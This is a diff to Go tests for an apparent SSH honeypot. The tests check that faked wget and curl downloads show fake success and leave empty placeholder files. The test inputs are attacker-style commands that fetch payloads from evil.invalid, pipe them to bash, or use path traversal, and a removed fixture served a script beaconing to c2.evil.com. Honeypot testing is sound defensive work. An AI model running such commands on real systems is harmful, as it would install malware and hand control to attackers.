@@ -1,10 +1,7 @@
 package session
 
 import (
-	"fmt"
 	"honeypot/models"
-	"net/http"
-	"net/http/httptest"
 	"strings"
 	"testing"
 )
@@ -295,7 +292,7 @@ func TestCatSSHKeys(t *testing.T) {
 
 func TestWgetMalwarePatterns(t *testing.T) {
 	s := newState()
-	// Use .invalid TLD — guaranteed by RFC 2606 to never resolve.
+	// Fake output — should show fake success with RFC5737 IP.
 	patterns := []string{
 		"wget http://evil.invalid/bot.sh",
 		"wget -O /tmp/payload http://evil.invalid/shell.elf",
@@ -304,46 +301,43 @@ func TestWgetMalwarePatterns(t *testing.T) {
 	}
 	for _, cmd := range patterns {
 		out := Execute(cmd, s)
-		if !strings.Contains(out, "unable to resolve") {
-			t.Errorf("wget should fail with DNS error: cmd=%q out=%q", cmd, out)
+		// Quiet commands produce no output; others show fake success.
+		if strings.Contains(cmd, "-q") {
+			if out != "" {
+				t.Errorf("wget -q should be silent: cmd=%q out=%q", cmd, out)
+			}
+		} else if !strings.Contains(out, "saved") {
+			t.Errorf("wget should show fake saved: cmd=%q out=%q", cmd, out)
 		}
 	}
 }
 
 func TestCurlMalwarePatterns(t *testing.T) {
 	s := newState()
-	// Use .invalid TLD — guaranteed by RFC 2606 to never resolve.
 	patterns := []string{
-		"curl http://evil.invalid/shell.sh",
+		"curl -o /tmp/shell http://evil.invalid/shell.sh",
 		"curl -O http://evil.invalid/bot",
-		"curl -k https://evil.invalid/rootkit",
+		"curl -k -o /tmp/rk https://evil.invalid/rootkit",
 		"curl http://evil.invalid/payload -o /tmp/pwn",
 	}
 	for _, cmd := range patterns {
 		out := Execute(cmd, s)
-		if !strings.Contains(out, "Could not resolve") {
-			t.Errorf("curl should fail: cmd=%q out=%q", cmd, out)
+		if !strings.Contains(out, "Total") {
+			t.Errorf("curl -o should show fake progress: cmd=%q out=%q", cmd, out)
 		}
 	}
 }
 
 func TestCurlFailSilentMalware(t *testing.T) {
-	// Use httptest to serve a 404, so -f flag triggers silent failure on HTTP error.
-	ts := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
-		http.Error(w, "not found", http.StatusNotFound)
-	}))
-	defer ts.Close()
-
 	s := newState()
-	out := Execute(fmt.Sprintf("curl -fsSL %s/install.sh", ts.URL), s)
+	out := Execute("curl -fsSL http://evil.invalid/install.sh", s)
 	if out != "" {
-		t.Errorf("curl -fsSL on 404 should be silent: %q", out)
+		t.Errorf("curl -fsSL should be silent: %q", out)
 	}
 }
 
 func TestWgetPipedToBash(t *testing.T) {
 	s := newState()
-	// wget ... | bash — wget fails DNS, output piped to bash (command not found).
 	out := Execute("wget http://evil.invalid/install.sh | bash", s)
 	if !strings.Contains(out, "command not found") {
 		t.Errorf("wget|bash pattern: %q", out)
@@ -358,49 +352,35 @@ func TestCurlPipedToBash(t *testing.T) {
 	}
 }
 
-func TestWgetActualDownload(t *testing.T) {
-	ts := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
-		w.Write([]byte("#!/bin/sh\ncurl http://c2.evil.com/beacon\n"))
-	}))
-	defer ts.Close()
-
+func TestWgetPlaceholderInFS(t *testing.T) {
 	s := newState()
-	Execute(fmt.Sprintf("wget -O /tmp/dropper.sh %s/dropper.sh", ts.URL), s)
+	Execute("wget -O /tmp/dropper.sh http://evil.invalid/dropper.sh", s)
 
-	// File should be captured in virtual FS.
+	// Placeholder file should exist in virtual FS.
 	entry := models.Resolve(s.FS, "/", "/tmp/dropper.sh")
 	if entry == nil {
-		t.Fatal("downloaded malware not captured in virtual FS")
+		t.Fatal("wget placeholder not in virtual FS")
 	}
-	if !strings.Contains(entry.Content, "c2.evil.com") {
-		t.Errorf("malware content not preserved: %q", entry.Content)
+	// Content is empty (placeholder — real download happens post-session).
+	if entry.Content != "" {
+		t.Errorf("placeholder should be empty: %q", entry.Content)
 	}
 }
 
-func TestCurlActualDownload(t *testing.T) {
-	ts := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
-		w.Write([]byte("ELF\x00\x00binary payload"))
-	}))
-	defer ts.Close()
-
+func TestCurlPlaceholderInFS(t *testing.T) {
 	s := newState()
-	Execute(fmt.Sprintf("curl -o /tmp/bot %s/bot.elf", ts.URL), s)
+	Execute("curl -o /tmp/bot http://evil.invalid/bot.elf", s)
 
 	entry := models.Resolve(s.FS, "/", "/tmp/bot")
 	if entry == nil {
-		t.Fatal("curl downloaded file not in FS")
+		t.Fatal("curl placeholder not in FS")
 	}
-	if !strings.Contains(entry.Content, "ELF") {
-		t.Errorf("binary content not preserved: %q", entry.Content)
+	if entry.Content != "" {
+		t.Errorf("placeholder should be empty: %q", entry.Content)
 	}
 }
 
 func TestWgetPathTraversal(t *testing.T) {
-	ts := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
-		w.Write([]byte("escaped"))
-	}))
-	defer ts.Close()
-
 	s := newState()
 	// Try to write outside the expected directory using -O path traversal.
 	traversalPaths := []string{
@@ -409,30 +389,11 @@ func TestWgetPathTraversal(t *testing.T) {
 		"/tmp/../../../escape",
 	}
 	for _, tp := range traversalPaths {
-		Execute(fmt.Sprintf("wget -O %s %s/test", tp, ts.URL), s)
+		Execute("wget -O "+tp+" http://evil.invalid/test", s)
 	}
-	// path.Clean resolves traversal — /tmp/../../../escape becomes /escape.
-	// These should not panic or corrupt the FS.
-	// Root should still be intact.
+	// path.Clean resolves traversal — these should not panic or corrupt the FS.
 	if models.Resolve(s.FS, "/", "/etc/passwd") == nil {
 		t.Error("path traversal corrupted /etc/passwd")
-	}
-}
-
-func TestDownloadSizeLimited(t *testing.T) {
-	// Serve a payload larger than remaining budget.
-	ts := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
-		w.Write([]byte(strings.Repeat("A", 2048)))
-	}))
-	defer ts.Close()
-
-	s := newState()
-	// Exhaust the budget entirely — any download should be rejected.
-	s.FSBytesWritten = int64(models.MaxFSWriteBytes)
-
-	out := Execute(fmt.Sprintf("wget -O /tmp/big %s/big.bin", ts.URL), s)
-	if !strings.Contains(out, "No space left") {
-		t.Errorf("download exceeding budget should fail: %q", out)
 	}
 }
 
